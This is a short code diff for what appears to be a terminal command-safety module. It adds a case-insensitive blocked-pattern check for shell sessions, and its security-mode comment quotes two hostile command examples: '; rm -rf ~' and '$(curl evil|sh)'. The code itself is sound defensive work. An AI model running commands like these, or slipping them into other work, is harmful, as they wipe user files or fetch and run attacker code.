@@ -158,6 +158,19 @@ export function isCommandAllowed(fullCommand: string, config: TerminalConfig) {
   return { allowed: true };
 }
 
+/**
+ * Returns the first blockedPatterns entry the command matches (case-insensitive
+ * substring), or null. Used as a safety net for shell sessions, which by design
+ * bypass the first-token allowlist (cd/source/&&/| are normal there).
+ */
+export function matchesBlockedPattern(fullCommand: string, config: TerminalConfig): string | null {
+  const lower = fullCommand.toLowerCase();
+  for (const pattern of config.blockedPatterns) {
+    if (pattern && lower.includes(pattern.toLowerCase())) return pattern;
+  }
+  return null;
+}
+
 // Shell metacharacters that allow chaining/redirection/subshells. In 'strict'
 // securityMode these are rejected so a command cannot escape the allowlist by
 // appending e.g. "; rm -rf ~" or "$(curl evil|sh)".
